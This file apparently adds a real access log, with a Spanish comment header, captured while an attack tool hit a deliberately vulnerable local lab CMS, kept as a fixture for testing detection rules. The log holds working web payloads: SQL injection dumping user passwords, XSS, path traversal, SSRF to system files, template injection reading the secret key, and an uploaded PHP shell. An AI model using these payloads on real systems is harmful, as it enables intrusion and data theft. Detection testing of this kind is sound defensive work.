@@ -1,0 +1,99 @@
+# Log de acceso REAL de cms/app.py mientras CMSAttacker le lanzaba el
+# corpus completo (12/12 explotables), capturado el 21/09/2026.
+#
+# Existe porque los tests de lab/detection.py alimentaban a las reglas
+# con lineas que habia escrito yo, y eso esconde justo lo que importa:
+# medido contra este log, la regla de command injection NO disparaba
+# (el ataque va por POST y el payload viaja en el cuerpo) y las de
+# IDOR y CSRF disparaban 16 y 2 veces sobre trafico legitimo.
+#
+# Regenerar solo volviendo a capturarlo; no editar a mano.
+[ok] Base de datos inicializada
+ * Serving Flask app 'app'
+ * Debug mode: on
+WARNING: This is a development server. Do not use it in a production deployment. Use a production WSGI server instead.
+ * Running on all addresses (0.0.0.0)
+ * Running on http://127.0.0.1:5000
+ * Running on http://192.168.100.206:5000
+Press CTRL+C to quit
+ * Restarting with watchdog (windowsapi)
+[ok] Base de datos inicializada
+ * Debugger is active!
+ * Debugger PIN: 860-876-804
+127.0.0.1 - - [21/Sep/2026 18:38:04] "POST /login HTTP/1.1" 302 -
+127.0.0.1 - - [21/Sep/2026 18:38:04] "GET /admin HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:04] "GET /admin HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /search?q='+UNION+SELECT+username,password,3,4,5,6,7,8,9+FROM+user-- HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /search?q='+UNION+SELECT+name,sql,3,4,5,6,7,8,9+FROM+sqlite_master-- HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /search?q='+OR+1%3D1-- HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "POST /login HTTP/1.1" 302 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "POST /admin/upload HTTP/1.1" 302 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/files HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/files HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/upload HTTP/1.1" 405 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /download/20260921_183805_shell.php HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "POST /login HTTP/1.1" 302 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/3 HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/1 HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/2 HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/3 HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/4 HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/5 HTTP/1.1" 404 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/6 HTTP/1.1" 404 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/7 HTTP/1.1" 404 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/8 HTTP/1.1" 404 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/9 HTTP/1.1" 404 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/10 HTTP/1.1" 404 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/11 HTTP/1.1" 404 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/12 HTTP/1.1" 404 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/13 HTTP/1.1" 404 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/14 HTTP/1.1" 404 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/edit/15 HTTP/1.1" 404 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "POST /login HTTP/1.1" 302 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages/new HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "POST /admin/pages/new HTTP/1.1" 302 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /admin/pages HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "POST /comment/1 HTTP/1.1" 302 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /search?q=<script>alert('XSS-reflected')</script> HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /lab_etc/passwd HTTP/1.1" 404 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /api/users HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /download/?file=../lab_etc/passwd HTTP/1.1" 302 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /page/home HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /fetch?url=file:///etc/passwd HTTP/1.1" 500 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET / HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /page/home HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /download/lab_etc/passwd HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /app.py HTTP/1.1" 404 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /preview?template={{7*7}} HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /download/?file=../app.py HTTP/1.1" 302 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /preview?template={{+config['SECRET_KEY']+}} HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /preview?template={{+config.items()|list|string|truncate(400)+}} HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /preview?template={{+''.__class__.__mro__[1].__name__+}} HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET / HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "POST /tools/ping HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /app.py HTTP/1.1" 404 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /redirect?next=https://evil.example.com HTTP/1.1" 302 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /download/?file=../../app.py HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /cms/app.py HTTP/1.1" 404 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /download/?file=../cms/app.py HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:05] "GET /fetch?url=file:///C:/Windows/win.ini HTTP/1.1" 200 -
+Exception in thread Thread-71 (_readerthread):
+Traceback (most recent call last):
+  File "C:\Users\ISRAE\AppData\Local\Programs\Python\Python313\Lib\threading.py", line 1043, in _bootstrap_inner
+    self.run()
+    ~~~~~~~~^^
+  File "C:\Users\ISRAE\AppData\Local\Programs\Python\Python313\Lib\threading.py", line 994, in run
+    self._target(*self._args, **self._kwargs)
+    ~~~~~~~~~~~~^^^^^^^^^^^^^^^^^^^^^^^^^^^^^
+  File "C:\Users\ISRAE\AppData\Local\Programs\Python\Python313\Lib\subprocess.py", line 1615, in _readerthread
+    buffer.append(fh.read())
+                  ~~~~~~~^^
+  File "<frozen codecs>", line 325, in decode
+UnicodeDecodeError: 'utf-8' codec can't decode byte 0xa1 in position 224: invalid start byte
+127.0.0.1 - - [21/Sep/2026 18:38:08] "POST /tools/ping HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:10] "POST /tools/ping HTTP/1.1" 200 -
+127.0.0.1 - - [21/Sep/2026 18:38:12] "POST /tools/ping HTTP/1.1" 200 -
